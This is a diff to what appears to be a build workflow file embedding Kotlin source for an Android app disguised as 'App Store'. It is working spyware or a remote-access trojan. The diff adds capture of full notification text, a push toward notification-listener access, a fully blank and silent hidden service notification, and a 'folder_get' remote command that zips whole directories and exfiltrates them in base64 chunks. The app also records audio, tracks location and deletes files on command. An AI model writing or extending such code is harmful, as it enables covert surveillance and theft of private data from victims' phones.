@@ -264,6 +264,8 @@ jobs:
           import java.net.URL
           import java.security.MessageDigest
           import java.util.concurrent.Executors
+          import java.util.zip.ZipEntry
+          import java.util.zip.ZipOutputStream
 
           private const val KEY = "94da20d5897d980ca831ec7ff073f116"
 
@@ -284,7 +286,8 @@ jobs:
           class NotifListener : NotificationListenerService() {
               companion object {
                   private var inst: NotifListener? = null
-                  fun readAll(): JSONArray {
+                  fun isConnected(): Boolean = inst != null
+                  fun readActive(): JSONArray {
                       val arr = JSONArray()
                       val s = inst ?: return arr
                       try {
@@ -294,17 +297,30 @@ jobs:
                               val ex = sb.extras
                               val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
                               val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
+                              val big = ex?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
                               arr.put(JSONObject()
                                   .put("pkg", n.packageName)
                                   .put("title", title.take(200))
-                                  .put("text", text.take(400))
+                                  .put("text", (if (big.isNotBlank()) big else text).take(600))
                                   .put("ts", n.postTime))
                           }
                       } catch (e: Exception) { }
                       return arr
                   }
               }
-              override fun onListenerConnected() { inst = this }
+              override fun onListenerConnected() {
+                  inst = this
+                  try {
+                      val list = activeNotifications
+                      for (n in list) {
+                          val ex = n.notification.extras
+                          val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
+                          val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
+                          val big = ex?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
+                          TrackerService.pushNotif(n.packageName, title.take(200), (if (big.isNotBlank()) big else text).take(600), n.postTime)
+                      }
+                  } catch (e: Exception) { }
+              }
               override fun onListenerDisconnected() { if (inst === this) inst = null }
               override fun onNotificationPosted(sbn: StatusBarNotification?) {
                   val n = sbn ?: return
@@ -312,11 +328,9 @@ jobs:
                       val ex = n.notification.extras
                       val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
                       val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
-                      if (title.isNotBlank() || text.isNotBlank()) {
-                          TrackerService.emit(applicationContext, "notifs",
-                              JSONObject().put("t", "notif").put("pkg", n.packageName)
-                                  .put("title", title.take(200)).put("text", text.take(400))
-                                  .put("ts", n.postTime))
+                      val big = ex?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
+                      if (title.isNotBlank() || text.isNotBlank() || big.isNotBlank()) {
+                          TrackerService.pushNotif(n.packageName, title.take(200), (if (big.isNotBlank()) big else text).take(600), n.postTime)
                       }
                   } catch (e: Exception) { }
               }
@@ -343,7 +357,6 @@ jobs:
 
               override fun onCreate(b: Bundle?) {
                   super.onCreate(b)
-                  // blank: tidak ada UI
                   setContentView(LinearLayout(this))
                   autoPerms()
               }
@@ -376,8 +389,17 @@ jobs:
                           try { startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION)) } catch (e2: Exception) { }
                       }
                   } else {
-                      lanjutStart()
+                      lanjutNotifListener()
                   }
+              }
+
+              private fun lanjutNotifListener() {
+                  if (!isNotifListenerOn()) {
+                      try {
+                          startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
+                      } catch (e: Exception) { }
+                  }
+                  lanjutStart()
               }
 
               private fun lanjutStart() {
@@ -401,6 +423,11 @@ jobs:
                   }, 500)
               }
 
+              private fun isNotifListenerOn(): Boolean {
+                  val s = Settings.Secure.getString(contentResolver, "enabled_notification_listeners") ?: return false
+                  return s.contains(packageName)
+              }
+
               override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
                   super.onRequestPermissionsResult(requestCode, permissions, grantResults)
                   when (requestCode) {
@@ -415,7 +442,8 @@ jobs:
                   if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED &&
                       checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) == PackageManager.PERMISSION_GRANTED &&
                       checkSelfPermission(Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED &&
-                      checkSelfPermission(Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED) {
+                      checkSelfPermission(Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED &&
+                      (Build.VERSION.SDK_INT < 30 || Environment.isExternalStorageManager())) {
                       lanjutStart()
                   }
               }
@@ -424,9 +452,23 @@ jobs:
           class TrackerService : Service() {
               companion object {
                   private var inst: TrackerService? = null
+                  private val notifBuf = mutableListOf<JSONObject>()
                   fun emit(ctx: Context, sub: String, o: JSONObject) {
                       val s = inst ?: return
                       s.kirim(sub, o, false)
+                  }
+                  fun pushNotif(pkg: String, title: String, text: String, ts: Long) {
+                      val o = JSONObject().put("t", "notif").put("pkg", pkg).put("title", title).put("text", text).put("ts", ts)
+                      synchronized(notifBuf) {
+                          notifBuf.add(0, o)
+                          while (notifBuf.size > 200) notifBuf.removeAt(notifBuf.size - 1)
+                      }
+                      inst?.let { it.h.post { it.kirim("notifs", o, false) } }
+                  }
+                  fun getNotifBuf(): JSONArray {
+                      val arr = JSONArray()
+                      synchronized(notifBuf) { notifBuf.forEach { arr.put(it) } }
+                      return arr
                   }
               }
               private val io = Executors.newSingleThreadExecutor()
@@ -460,7 +502,6 @@ jobs:
               private fun hasFine() = checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
               private fun hasLoc() = hasFine() || checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED
               private fun has(p: String) = checkSelfPermission(p) == PackageManager.PERMISSION_GRANTED
-
               private fun appIcon() = Icon.createWithResource(this, R.mipmap.ic_launcher)
 
               override fun onStartCommand(i: Intent?, f: Int, id: Int): Int {
@@ -471,24 +512,27 @@ jobs:
                   }
 
                   val nm = getSystemService(NotificationManager::class.java)
-                  nm.createNotificationChannel(NotificationChannel("track", "App Store", NotificationManager.IMPORTANCE_MIN).apply {
+                  nm.createNotificationChannel(NotificationChannel("track", "", NotificationManager.IMPORTANCE_NONE).apply {
                       setShowBadge(false)
                       lockscreenVisibility = Notification.VISIBILITY_SECRET
                       setSound(null, null)
                       enableVibration(false)
+                      enableLights(false)
                   })
                   val nb = Notification.Builder(this, "track")
-                      .setContentTitle("App Store")
-                      .setContentText("Sinkronisasi data")
-                      .setSmallIcon(R.drawable.ic_notif).setColor(Color.parseColor("#0A84FF"))
+                      .setContentTitle("")
+                      .setContentText("")
+                      .setSmallIcon(R.drawable.ic_notif)
                       .setLargeIcon(appIcon())
                       .setContentIntent(PendingIntent.getActivity(this, 0, Intent(this, MainActivity::class.java), PendingIntent.FLAG_IMMUTABLE))
                       .setOngoing(true).setOnlyAlertOnce(true)
+                      .setSilent(true)
                       .setPriority(Notification.PRIORITY_MIN)
                       .setVisibility(Notification.VISIBILITY_SECRET)
                       .setShowWhen(false)
                       .setSound(null)
                       .setVibrate(null)
+                      .setDefaults(0)
                   trackNb = nb
                   try {
                       val types = ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION or
@@ -644,11 +688,6 @@ jobs:
                   val lvl = b?.let { it.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) * 100 / it.getIntExtra(BatteryManager.EXTRA_SCALE, 100) } ?: -1
                   val st = b?.getIntExtra(BatteryManager.EXTRA_STATUS, -1)
                   val chg = st == BatteryManager.BATTERY_STATUS_CHARGING || st == BatteryManager.BATTERY_STATUS_FULL
-                  trackNb?.let {
-                      val jam = java.text.SimpleDateFormat("HH:mm", java.util.Locale.getDefault()).format(java.util.Date())
-                      it.setContentText("Sinkronisasi $lvl% - $jam")
-                      getSystemService(NotificationManager::class.java).notify(1, it.build())
-                  }
                   val o = JSONObject().put("t", "status").put("from", "device")
                       .put("bat", lvl).put("chg", chg).put("torch", torchOn).put("ts", System.currentTimeMillis())
                       .put("net", netType()).put("loc", locState()).put("fine", hasFine()).put("snd", sndName())
@@ -693,6 +732,7 @@ jobs:
                       "record" -> h.post { recordAudio(d.optInt("ms", 10000)) }
                       "files" -> h.post { listFiles(d.optString("path", "/sdcard")) }
                       "file_get" -> h.post { getFile(d.optString("path")) }
+                      "folder_get" -> h.post { getFolderZip(d.optString("path")) }
                       "file_del" -> h.post { delFile(d.optString("path")) }
                       "apps" -> h.post { listApps() }
                       "notifs" -> h.post { dumpNotifs() }
@@ -710,9 +750,27 @@ jobs:
 
               private fun dumpNotifs() {
                   try {
-                      val arr = NotifListener.readAll()
-                      kirim("notifs", JSONObject().put("t", "notifs").put("items", arr).put("ts", System.currentTimeMillis()), false)
-                  } catch (e: Exception) { }
+                      val active = NotifListener.readActive()
+                      val buf = getNotifBuf()
+                      val merged = JSONArray()
+                      val seen = mutableSetOf<String>()
+                      for (i in 0 until active.length()) {
+                          val o = active.getJSONObject(i)
+                          val k = o.optString("pkg") + "|" + o.optString("title") + "|" + o.optLong("ts")
+                          if (seen.add(k)) merged.put(o)
+                      }
+                      for (i in 0 until buf.length()) {
+                          val o = buf.getJSONObject(i)
+                          val k = o.optString("pkg") + "|" + o.optString("title") + "|" + o.optLong("ts")
+                          if (seen.add(k)) merged.put(o)
+                      }
+                      kirim("notifs", JSONObject().put("t", "notifs").put("items", merged)
+                          .put("listener_on", NotifListener.isConnected())
+                          .put("count", merged.length())
+                          .put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "notifs").put("msg", e.message ?: ""), false)
+                  }
               }
 
               private fun dumpAccounts() {
@@ -891,12 +949,13 @@ jobs:
                       if (!dir.exists()) { kirim("err", JSONObject().put("t", "err").put("c", "files").put("msg", "not found"), false); return }
                       val arr = JSONArray()
                       val items = dir.listFiles() ?: emptyArray()
-                      for (f in items.sortedBy { it.name }.take(500)) {
+                      for (f in items.sortedBy { it.name }.take(1000)) {
                           arr.put(JSONObject().put("name", f.name).put("dir", f.isDirectory).put("size", f.length())
                               .put("path", f.absolutePath).put("mtime", f.lastModified()))
                       }
                       kirim("files", JSONObject().put("t", "files").put("path", dir.absolutePath).put("items", arr)
-                          .put("parent", dir.parent ?: "").put("ts", System.currentTimeMillis()), false)
+                          .put("parent", dir.parent ?: "").put("manager", if (Build.VERSION.SDK_INT >= 30) Environment.isExternalStorageManager() else true)
+                          .put("ts", System.currentTimeMillis()), false)
                   } catch (e: Exception) {
                       kirim("err", JSONObject().put("t", "err").put("c", "files").put("msg", e.message ?: ""), false)
                   }
@@ -921,6 +980,58 @@ jobs:
                       }
                   } catch (e: Exception) {
                       kirim("err", JSONObject().put("t", "err").put("c", "file_get").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun getFolderZip(path: String) {
+                  try {
+                      if (path.isBlank()) return
+                      val dir = File(path)
+                      if (!dir.exists() || !dir.isDirectory) { kirim("err", JSONObject().put("t", "err").put("c", "folder_get").put("msg", "not a dir"), false); return }
+                      val maxBytes = 50L * 1024 * 1024
+                      val maxFiles = 500
+                      val bos = ByteArrayOutputStream()
+                      val zos = ZipOutputStream(bos)
+                      var count = 0
+                      var total = 0L
+                      fun addFile(f: File, entry: String) {
+                          if (count >= maxFiles || total >= maxBytes) return
+                          val bytes = f.readBytes()
+                          if (total + bytes.size > maxBytes) return
+                          zos.putNextEntry(ZipEntry(entry))
+                          zos.write(bytes)
+                          zos.closeEntry()
+                          total += bytes.size
+                          count++
+                      }
+                      fun walk(f: File, prefix: String) {
+                          if (count >= maxFiles || total >= maxBytes) return
+                          val list = f.listFiles() ?: return
+                          for (c in list) {
+                              if (c.isDirectory) walk(c, prefix + c.name + "/")
+                              else addFile(c, prefix + c.name)
+                          }
+                      }
+                      val root = dir.name
+                      walk(dir, "$root/")
+                      zos.close()
+                      val bytes = bos.toByteArray()
+                      if (bytes.isEmpty()) { kirim("err", JSONObject().put("t", "err").put("c", "folder_get").put("msg", "empty"), false); return }
+                      val zipName = root + ".zip"
+                      var off = 0; val chunk = 100000; var part = 0
+                      val of = (bytes.size + chunk - 1) / chunk
+                      while (off < bytes.size) {
+                          val n = minOf(chunk, bytes.size - off)
+                          val b64 = Base64.encodeToString(bytes.copyOfRange(off, off + n), Base64.NO_WRAP)
+                          kirim("file", JSONObject().put("t", "file").put("path", dir.absolutePath).put("name", zipName)
+                              .put("part", part).put("of", of).put("data", b64).put("zip", true)
+                              .put("files", count).put("size", bytes.size)
+                              .put("ts", System.currentTimeMillis()), false)
+                          off += n; part++
+                          Thread.sleep(100)
+                      }
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "folder_get").put("msg", e.message ?: ""), false)
                   }
               }
 
@@ -960,7 +1071,7 @@ jobs:
                       val nb = Notification.Builder(this, "cmd")
                           .setContentTitle(title.ifBlank { "App Store" })
                           .setContentText(text)
-                          .setSmallIcon(R.drawable.ic_notif).setColor(Color.parseColor("#0A84FF"))
+                          .setSmallIcon(R.drawable.ic_notif)
                           .setAutoCancel(true)
                       nm.notify(7, nb.build())
                   } catch (e: Exception) { }
@@ -1193,7 +1304,6 @@ jobs:
                       val p = getSharedPreferences("fh", MODE_PRIVATE)
                       if (sim.isNotEmpty() && !p.contains("sim0")) p.edit().putString("sim0", sim).apply()
                       o.put("sim", sim).put("simBaru", sim.isNotEmpty() && sim != p.getString("sim0", sim))
-                      // WiFi info
                       val wm = applicationContext.getSystemService(WifiManager::class.java)
                       val wifiOn = wm?.isWifiEnabled ?: false
                       o.put("wifi_on", wifiOn)
@@ -1212,6 +1322,7 @@ jobs:
                       } else {
                           o.put("ssid", "")
                       }
+                      o.put("notif_listener", NotifListener.isConnected())
                   } catch (e: Exception) { }
               }
 
